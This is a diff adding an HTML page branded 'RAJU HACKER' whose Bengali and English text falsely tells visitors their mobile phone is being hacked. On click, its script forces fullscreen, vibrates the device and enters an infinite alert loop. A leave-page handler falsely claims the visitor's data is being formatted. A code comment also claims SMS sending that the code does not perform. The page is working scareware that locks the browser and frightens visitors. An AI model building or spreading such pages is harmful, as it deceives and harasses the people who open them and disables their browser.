@@ -1,0 +1,41 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>𝐑𝐀𝐉𝐔 𝐇𝐀𝐂𝐊𝐄𝐑 - Alert</title>
+    <style>
+        body { background-color: black; color: red; text-align: center; padding-top: 50px; font-family: sans-serif; }
+    </style>
+</head>
+<body onclick="startPanic()">
+
+    <h1>𝐑𝐀𝐉𝐔 𝐇𝐀𝐂𝐊𝐄𝐑</h1>
+    <p>CRITICAL SYSTEM ERROR!</p>
+    <p>আপনার মোবাইল হ্যাকিং হয়ে যাচ্ছে)ে!</p>
+    <p>(hack off)</p>
+
+    <script>
+        function startPanic() {
+            // ফুলস্ক্রিন করার চেষ্টা
+            let elem = document.documentElement;
+            if (elem.requestFullscreen) { elem.requestFullscreen(); }
+
+            // বারবার ভাইব্রেট হবেএবং ওইখান থেকে বের হওয়ার পরেও বারবার এসএমএস ও করবে (Android-এ কাজ করবে)
+            if (navigator.vibrate) {
+                navigator.vibrate([500, 200, 500, 200, 500]);
+            }
+
+            // ইনফিনিট লুপ
+            while(true) {
+                alert("Alert!\n\n𝐑𝐀𝐉𝐔 𝐇𝐀𝐂𝐊𝐄𝐑\nআপনার মোবাইল হ্যাকিং হয়ে গেছে!");
+            }
+        }
+        
+        // ট্যাব বন্ধ করার চেষ্টা করলে বাধা দেওয়া
+        window.onbeforeunload = function() {
+            return "Are you sure? Your data is being formatted!";
+        };
+    </script>
+</body>
+</html>
